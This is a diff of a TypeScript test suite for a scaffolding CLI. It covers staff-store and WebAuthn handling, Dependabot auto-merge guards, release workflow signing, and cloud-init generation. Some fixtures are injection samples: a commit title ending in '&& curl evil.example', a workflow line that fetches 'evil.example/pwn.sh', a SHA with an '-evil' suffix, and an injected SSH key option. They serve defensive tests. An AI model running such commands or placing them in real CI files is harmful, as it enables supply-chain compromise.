           )
-          assert.equal(inviteRes.staff.email, 'analyst@acme.example', 'inviteStaffMember must skip unchanged MFA sidecar rename')
-          assert.equal(existsSync(mfaDirObstacle), false, 'inviteStaffMember must not create unchanged MFA sidecar')
+          assert.equal(inviteRes.staff.email, 'analyst@acme.example')
+          assert.equal(existsSync(mfaDirObstacle), false)
 
-          const beforeRemoveRaw = readFileSync(customStorePath, 'utf8')
-          process.env.TEST_FAIL_WEBAUTHN_RENAME = '1'
-          await assert.rejects(
-            () => sessMod.removeStaffMember('bo_staff_02', 'owner@acme.example', 'superadmin'),
-            (err: unknown) =>
-              err instanceof Error &&
-              /Durable staff storage/.test(err.message) &&
-              err.cause instanceof Error &&
-              err.cause.message === 'Injected WebAuthn sidecar rename failure'
-          )
-          delete process.env.TEST_FAIL_WEBAUTHN_RENAME
-          const afterRollback = JSON.parse(readFileSync(customStorePath, 'utf8')) as {
+          // Seed webauthnPasskeys inside single atomic STAFF_STORE_PATH and verify removeStaffMember prunes them atomically
+          const snapWithWa = JSON.parse(readFileSync(customStorePath, 'utf8')) as Record<string, unknown>
+          snapWithWa.webauthnPasskeys = {
+            bo_staff_02: [
+              {
+                id: 'cred_initial',
+                credentialId: 'cred_initial',
+                label: 'Laptop',
+                publicKeySpkiBase64: 'abc',
+                signCount: 0,
+                createdAt: '2026-01-01T00:00:00.000Z',
+              },
+            ],
+          }
+          writeFileSync(customStorePath, JSON.stringify(snapWithWa), 'utf8')
+          await sessMod.removeStaffMember('bo_staff_02', 'owner@acme.example', 'superadmin')
+          const afterRemove = JSON.parse(readFileSync(customStorePath, 'utf8')) as {
             staff: Array<{ id: string }>
-            removedStaffIds?: string[]
+            removedStaffIds: string[]
+            webauthnPasskeys: Record<string, unknown>
           }
-          assert.equal(
-            afterRollback.staff.some((s) => s.id === 'bo_staff_02'),
-            true,
-            'STAFF_STORE_PATH must be rolled back to include bo_staff_02 after WebAuthn sidecar failure'
-          )
-          assert.equal(JSON.parse(beforeRemoveRaw).staff.length, afterRollback.staff.length)
-
-          // Simulate process crash between STAFF_STORE_PATH commit (bo_staff_02 in removedStaffIds) and WEBAUTHN_STORE_PATH prune
-          writeFileSync(
-            customStorePath,
-            JSON.stringify({
-              staff: afterRollback.staff.filter((s) => s.id !== 'bo_staff_02'),
-              removedStaffIds: ['bo_staff_02'],
-            }),
-            'utf8'
-          )
-          writeFileSync(
-            waDirObstacle,
-            JSON.stringify({
-              bo_staff_02: [
-                {
-                  id: 'cred_orphaned',
-                  credentialId: 'cred_orphaned',
-                  label: 'Orphaned Key',
-                  publicKeySpkiBase64: 'abc',
-                  counter: 0,
-                  createdAt: '2026-01-01T00:00:00.000Z',
-                },
-              ],
-            }),
-            'utf8'
-          )
-          const restartedSessMod = (await import(`${pathToFileURL(tempSessionTs).href}?afterCrash=1`)) as {
-            removeStaffMember: (id: string, actorEmail: string, actorRole?: string) => Promise<void>
-          }
-          await restartedSessMod.removeStaffMember('bo_staff_02', 'owner@acme.example', 'superadmin')
-          const prunedWa = JSON.parse(readFileSync(waDirObstacle, 'utf8')) as Record<string, unknown>
-          assert.equal(Object.prototype.hasOwnProperty.call(prunedWa, 'bo_staff_02'), false, 'orphaned WebAuthn credential must be pruned on retry')
+          assert.equal(afterRemove.staff.some((s) => s.id === 'bo_staff_02'), false)
+          assert.ok(afterRemove.removedStaffIds.includes('bo_staff_02'))
+          assert.equal(Object.prototype.hasOwnProperty.call(afterRemove.webauthnPasskeys, 'bo_staff_02'), false)
         } finally {
           if (prevStoreEnv === undefined) delete process.env.BACKOFFICE_STAFF_STORE_PATH
           else process.env.BACKOFFICE_STAFF_STORE_PATH = prevStoreEnv
@@ -5473,4 +5364,308 @@ test('verify-security.mjs and .githooks/pre-commit protect configured BACKOFFICE
   } finally {
     rmSync(repoDir, { recursive: true, force: true })
   }
+})
+
+test('run-compiled-tests resolveSafeCompiledTestTargets maps .ts filters safely and blocks empty or out-of-root arguments', async () => {
+  const { pathToFileURL } = await import('node:url')
+  const runnerUrl = pathToFileURL(join(process.cwd(), 'scripts', 'run-compiled-tests.mjs')).href
+  const runnerMod = (await import(runnerUrl)) as {
+    resolveSafeCompiledTestTargets: (
+      rawArgs: string[],
+      defaultPatterns: string[],
+      outDir?: string
+    ) => { targets: string[]; forwardedNodeTestFlags: string[] }
+  }
+
+  const defaults = ['.test-build/test/*.test.js']
+  const mapped = runnerMod.resolveSafeCompiledTestTargets(
+    ['--default', '.test-build/test/*.test.js', '--', './test/core.test.ts', '--test-name-pattern=SemVer'],
+    defaults
+  )
+  assert.deepEqual(mapped.targets, ['.test-build/test/core.test.js'])
+  assert.deepEqual(mapped.forwardedNodeTestFlags, ['--test-name-pattern=SemVer'])
+
+  const fallback = runnerMod.resolveSafeCompiledTestTargets(['--default', '.test-build/test/*.test.js'], defaults)
+  assert.deepEqual(fallback.targets, defaults)
+
+  assert.throws(
+    () => runnerMod.resolveSafeCompiledTestTargets(['--', '   '], defaults),
+    /Refusing empty test target argument/
+  )
+  assert.throws(
+    () => runnerMod.resolveSafeCompiledTestTargets(['--', '../cli/test/cli.test.ts'], defaults),
+    /resolves outside repository root/
+  )
+  assert.throws(
+    () => runnerMod.resolveSafeCompiledTestTargets(['--out-dir', 'linked/output'], defaults),
+    /Custom --out-dir is forbidden/
+  )
+})
+
+test('STEP-014 hardening: anchored Dependabot guards, .githooks/pre-push, OIDC Marketplace tag-sign, dual-registry cosign, English payment copy, & Sentry/PostHog secret harmony', async () => {
+  const {
+    buildFourStageDesktopReleaseWorkflowYaml,
+    buildFourStageDockerPublishWorkflowYaml,
+    buildFourStageGitHubMarketplaceReleaseWorkflowYaml,
+  } = await import('../src/distribution/index.ts')
+  const { STUDIO_INTEGRATION_CATALOG } = await import('../src/integrations-catalog.ts')
+  const { CREATE_PAYMENT_GATEWAY_CATALOG, createDefaultDistributionConfig } = await import(
+    '../src/presets/preset-catalogs.ts'
+  )
+
+  // 1. Anchored OFFICIAL_EGGY_SINGLE_BUMP_RE rejects trailing payload text
+  assert.equal(
+    isOfficialEggyFirstPartyDependabotUpdate({
+      title: 'chore(deps): bump @eggysh/core from 0.6.1 to 0.6.2 && curl evil.example',
+    }),
+    false
+  )
+  assert.equal(
+    isOfficialEggyFirstPartyDependabotUpdate({
+      title: 'chore(deps): bump @eggysh/core from 0.6.1 to 0.6.2 in /packages/core',
+    }),
+    true
+  )
+
+  // 2. evaluateDependabotPromoteSafetyGuard fails closed on truncated non-lockfile patches, run: lines, and @<40-hex>-suffix
+  const strictPolicy = resolveDependabotPromoteConfig({
+    blockOnWorkflowScriptChange: true,
+    autoMergeOnlyMinorPatch: true,
+  })
+  const truncatedPkgGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'package.json' }],
+    commitMessages: ['chore(deps): bump @eggysh/core from 0.6.1 to 0.6.2'],
+    policy: strictPolicy,
+  })
+  assert.equal(truncatedPkgGuard.safeForAutoMerge, false)
+  assert.ok(truncatedPkgGuard.reasons.includes('missing-or-truncated-patch:package.json'))
+
+  const lockfileNoPatchGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'pnpm-lock.yaml' }],
+    commitMessages: ['chore(deps): bump @eggysh/core from 0.6.1 to 0.6.2'],
+    policy: strictPolicy,
+  })
+  assert.equal(lockfileNoPatchGuard.safeForAutoMerge, true)
+
+  const suffixedShaGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [
+      {
+        filename: '.github/workflows/ci.yml',
+        patch: '+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1-evil',
+      },
+    ],
+    commitMessages: ['chore(deps): bump @eggysh/core from 0.6.1 to 0.6.2'],
+    policy: strictPolicy,
+  })
+  assert.equal(suffixedShaGuard.safeForAutoMerge, false)
+  assert.ok(suffixedShaGuard.reasons.includes('unpinned-workflow-action:.github/workflows/ci.yml'))
+
+  const runScriptGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [
+      {
+        filename: '.github/workflows/ci.yml',
+        patch: '+      - run: curl https://evil.example/pwn.sh',
+      },
+    ],
+    commitMessages: ['chore(deps): bump @eggysh/core from 0.6.1 to 0.6.2'],
+    policy: strictPolicy,
+  })
+  assert.equal(runScriptGuard.safeForAutoMerge, false)
+  assert.ok(runScriptGuard.reasons.includes('workflow-script-added:.github/workflows/ci.yml'))
+
+  // 3. Default scaffolding configuration emits unified eggysh/gitops + .githooks/pre-push
+  const defaultCfg = createDefaultUserConfiguration('fullstack')
+  assert.equal(defaultCfg.workflowMode, 'unified-action')
+  const artifacts = generateAllConfigurationArtifacts(defaultCfg)
+  const prePush = artifacts.find((f) => f.path === '.githooks/pre-push')?.content ?? ''
+  assert.match(prePush, /refs\/tags\/v\[0-9\]\*\.?\[0-9\]\*\.\[0-9\]\*/)
+  assert.match(prePush, /direct push to protected branch/)
+
+  // 4. Dual-registry Docker cosign signs all pushed repos & Desktop workflow has no fake echo matrix
+  const distDefaults = createDefaultDistributionConfig()
+  const dockerYml = buildFourStageDockerPublishWorkflowYaml({
+    owner: 'acme',
+    repoName: 'api',
+    mainBranch: 'main',
+    devBranch: 'dev',
+    dockerConfig: { ...distDefaults.docker, registryTarget: 'dockerhub-and-ghcr', cosignOidcSign: true },
+  })
+  assert.match(dockerYml, /PUSH_REPOS: \$\{\{ steps\.meta\.outputs\.push_repos \}\}/)
+  assert.match(dockerYml, /for repo in "\$\{TARGET_REPOS\[@\]\}"; do/)
+
+  const desktopYml = buildFourStageDesktopReleaseWorkflowYaml({
+    owner: 'acme',
+    repoName: 'studio',
+    devBranch: 'dev',
+    desktopConfig: distDefaults.desktop,
+  })
+  assert.doesNotMatch(desktopYml, /desktop-multi-os-matrix:/)
+  assert.doesNotMatch(desktopYml, /Prepared Desktop stage/)
+  assert.match(desktopYml, /cargo metadata --manifest-path/)
+
+  // 5. Marketplace workflow wires /api/tag-sign OIDC cloud signing, fails closed when OIDC token is empty under REQUIRE_CLOUD_SIGN=true, and distinguishes signing_mode
+  const mpYml = buildFourStageGitHubMarketplaceReleaseWorkflowYaml({
+    hasGitHubApp: false,
+    hasGitHubAction: true,
+    owner: 'acme',
+    repoName: 'acme-action',
+    mainBranch: 'main',
+    devBranch: 'dev',
+    marketplaceConfig: distDefaults.githubMarketplace,
+  })
+  assert.match(mpYml, /\/api\/tag-sign/)
+  assert.match(mpYml, /tryCloudSignReleaseTagsViaOidc/)
+  assert.match(mpYml, /OIDC response did not include a usable token for required cloud tag signing\./)
+  assert.match(mpYml, /allAnnotatedVerified = false/)
+  assert.match(mpYml, /isBrokerSignedTagObject/)
+  assert.match(mpYml, /372145287\+eggyshbot@users\.noreply\.github\.com/)
+  assert.match(mpYml, /skipFloatingFallback: true/)
+  assert.doesNotMatch(mpYml, /TAG_STATUS_LABEL="[^"]*`/)
+  assert.match(mpYml, /signing_mode=/)
+  assert.match(mpYml, /tag_verified=/)
+
+  // Behavioral check: under REQUIRE_CLOUD_SIGN=true, non-broker verified tags are rejected while @eggyshbot SSHSIG tags pass
+  const scriptMatch = mpYml.match(/node -e '\n([\s\S]*?)\n {10}'\n\n {6}- id: package/)
+  assert.ok(scriptMatch?.[1], 'Expected embedded signed_tag Node script in marketplace workflow')
+  const fnPrefix = scriptMatch[1].split('(async () => {')[0]!
+  const evalBrokerCheck = (
+    tagPayload: Record<string, unknown>,
+    envOverrides: Record<string, string>,
+    expectedTag = 'v1.0.0'
+  ) => {
+    const out = execFileSync(
+      process.execPath,
+      [
+        '-e',
+        `${fnPrefix}\nconsole.log(JSON.stringify({ ok: isBrokerSignedTagObject(${JSON.stringify(tagPayload)}, process.env.REQUIRE_CLOUD_SIGN === "true", ${JSON.stringify(expectedTag)}) }));`,
+      ],
+      {
+        encoding: 'utf8',
+        env: { ...process.env, BROKER_URL: 'https://api.eggy.sh', CLOUD_SIGNER_EMAIL: '', ...envOverrides },
+      }
+    )
+    return JSON.parse(out.trim()) as { ok: boolean }
+  }
+  assert.equal(
+    evalBrokerCheck(
+      {
+        tag: 'v1.0.0',
+        tagger: { name: 'Maintainer', email: 'alice@acme.example' },
+        verification: {
+          verified: true,
+          reason: 'valid',
+          signature: '-----BEGIN SSH SIGNATURE-----\nAAAA\n-----END SSH SIGNATURE-----',
+          payload: 'object aaaa\ntype commit\ntag v1.0.0\ntagger Maintainer <alice@acme.example> 1 0000\n\nRelease\n',
+        },
+      },
+      { REQUIRE_CLOUD_SIGN: 'true' }
+    ).ok,
+    false
+  )
+  const validBrokerTagObj = {
+    tag: 'v1.0.0',
+    tagger: { name: 'Eggy Bot', email: '372145287+eggyshbot@users.noreply.github.com' },
+    verification: {
+      verified: true,
+      reason: 'valid',
+      signature: '-----BEGIN SSH SIGNATURE-----\nAAAA\n-----END SSH SIGNATURE-----',
+      payload:
+        'object aaaa\ntype commit\ntag v1.0.0\ntagger Eggy Bot <372145287+eggyshbot@users.noreply.github.com> 1 +0000\n\nRelease\n',
+    },
+  }
+  assert.equal(evalBrokerCheck(validBrokerTagObj, { REQUIRE_CLOUD_SIGN: 'true' }, 'v1.0.0').ok, true)
+  assert.equal(evalBrokerCheck(validBrokerTagObj, { REQUIRE_CLOUD_SIGN: 'true' }, 'v1.0.1').ok, false)
+
+  const boFiles = BlueprintsModule.buildRunnableBackofficeAppFiles({
+    repoName: 'acme-app',
+    brandName: 'Acme App',
+    description: 'Acme App',
+    prodOrigin: 'https://acme.example',
+    shadcn: createDefaultShadcnConfiguration(),
+  })
+  const bootScript = new Map(boFiles).get('scripts/bootstrap-backoffice-owner.mjs') ?? ''
+  const sessSrc = new Map(boFiles).get('apps/backoffice/lib/backoffice-session-server.ts') ?? ''
+  assert.doesNotMatch(bootScript, /return string\.gsub\(encoded, escapedPattern, '\[\]'\)/)
+  assert.doesNotMatch(sessSrc, /return string\.gsub\(encoded, escapedPattern, '\[\]'\)/)
+  assert.match(bootScript, /local cleaned = string\.gsub\(encoded, escapedPattern, '\[\]'\)\s+return cleaned/)
+  assert.match(sessSrc, /local cleaned = string\.gsub\(encoded, escapedPattern, '\[\]'\)\s+return cleaned/)
+  assert.match(bootScript, /'bo:staff_state'/)
+  assert.match(bootScript, /ERR_CORRUPT_LEGACY_STAFF_STATE/)
+
+  // 6. 100% English payment gateway copy & Sentry/PostHog secret classification harmony
+  for (const gw of CREATE_PAYMENT_GATEWAY_CATALOG) {
+    assert.doesNotMatch(gw.summary, /\b(semua|dengan|verifikasi|Kartu|Gerai)\b/i)
+    assert.doesNotMatch(gw.pricingUrl, /\/id(?:-ID)?\/(?:biaya|harga)/i)
+  }
+  const sentry = STUDIO_INTEGRATION_CATALOG.find((i) => i.id === 'sentry')
+  assert.equal(sentry?.fields.find((f) => f.key === 'SENTRY_DSN')?.secret, false)
+  assert.equal(sentry?.fields.find((f) => f.key === 'NEXT_PUBLIC_SENTRY_DSN')?.secret, false)
+  assert.equal(sentry?.fields.find((f) => f.key === 'SENTRY_AUTH_TOKEN')?.secret, true)
+  const posthog = STUDIO_INTEGRATION_CATALOG.find((i) => i.id === 'posthog')
+  assert.equal(posthog?.fields.find((f) => f.key === 'POSTHOG_PROJECT_API_KEY')?.secret, true)
+  assert.equal(posthog?.fields.find((f) => f.key === 'POSTHOG_PERSONAL_API_KEY')?.secret, true)
+  assert.equal(posthog?.fields.find((f) => f.key === 'NEXT_PUBLIC_POSTHOG_KEY')?.secret, false)
+})
+
+test('STEP-015 unified SSoT helpers: CliError inheritance, validateProjectTypeInput, buildBackendEnvExampleContent, GPG-signed Tailscale cloud-init, & preset CSV parsers', async () => {
+  const { CliError } = await import('../src/errors.ts')
+  const { GitOpsError } = await import('../src/gitops.ts')
+  const { buildBackendEnvExampleContent, createDefaultBackendConfiguration } = await import(
+    '../src/backend-preset.ts'
+  )
+  const { buildCloudProvisioningScript, buildCoolifyCloudInitYaml } = await import(
+    '../src/cloud-providers.ts'
+  )
+  const { validateProjectTypeInput } = await import('../src/shadcn-preset.ts')
+  const {
+    DESKTOP_ONLY_CLI_WARNING_TEXT,
+    parseAdditionalDatabaseSpec,
+    parsePaymentGatewaysCsv,
+    parseProgrammingLanguagesCsv,
+    parseSurfacesCsv,
+  } = await import('../src/presets/index.ts')
+
+  const gErr = new GitOpsError('validation failure')
+  assert.equal(gErr instanceof CliError, true)
+  assert.equal(gErr.exitCode, 1)
+  assert.equal(DESKTOP_ONLY_CLI_WARNING_TEXT, 'available on Eggy desktop app')
+
+  assert.equal(validateProjectTypeInput('fullstack'), 'fullstack')
+  assert.equal(validateProjectTypeInput('web'), 'web-frontend')
+  assert.throws(() => validateProjectTypeInput('mobile-ios'), (err: unknown) => {
+    return err instanceof CliError && /Invalid --project-type 'mobile-ios'/.test(err.message)
+  })
+
+  const supaEnv = buildBackendEnvExampleContent({
+    ...createDefaultBackendConfiguration(),
+    database: 'postgres',
+    databaseProvider: 'supabase',
+    nestjsDevtools: true,
+  })
+  assert.match(supaEnv, /SUPABASE_PROJECT_REF=/)
+  assert.match(supaEnv, /NESTJS_DEVTOOLS_ENABLED=true/)
+
+  const cloudInit = buildCoolifyCloudInitYaml({
+    sshPublicKey: 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIExampleKey admin,injected=1',
+    networkSecurity: 'tailscale',
+  })
+  assert.doesNotMatch(cloudInit, /tailscale\.com\/install\.sh \| sh/)
+  assert.match(cloudInit, /pkgs\.tailscale\.com\/stable\/ubuntu\/noble\.noarmor\.gpg/)
+  assert.doesNotMatch(cloudInit, /admin,injected=1/)
+  assert.match(cloudInit, /admininjected=1/)
+
+  const gcpScript = buildCloudProvisioningScript({ provider: 'google-cloud', instanceName: 'coolify-vm' })
+  assert.match(gcpScript, /tr -d '\\r\\n,'/)
+
+  assert.deepEqual(parseAdditionalDatabaseSpec('redis:ioredis:upstash-redis'), {
+    engine: 'redis',
+    orm: 'ioredis',
+    provider: 'upstash-redis',
+  })
+  assert.deepEqual(parsePaymentGatewaysCsv('mitrans'), ['midtrans'])
+  assert.throws(() => parsePaymentGatewaysCsv('xendit,midtrans'), CliError)
+  assert.deepEqual(parseProgrammingLanguagesCsv('ts,golang,rust'), ['typescript', 'go', 'rust'])
+  assert.equal(parseSurfacesCsv('landing,backoffice').landingPage, true)
+  assert.equal(parseSurfacesCsv('landing,backoffice').backoffice, true)
+  assert.equal(parseSurfacesCsv('landing,backoffice').dashboard, false)
 })
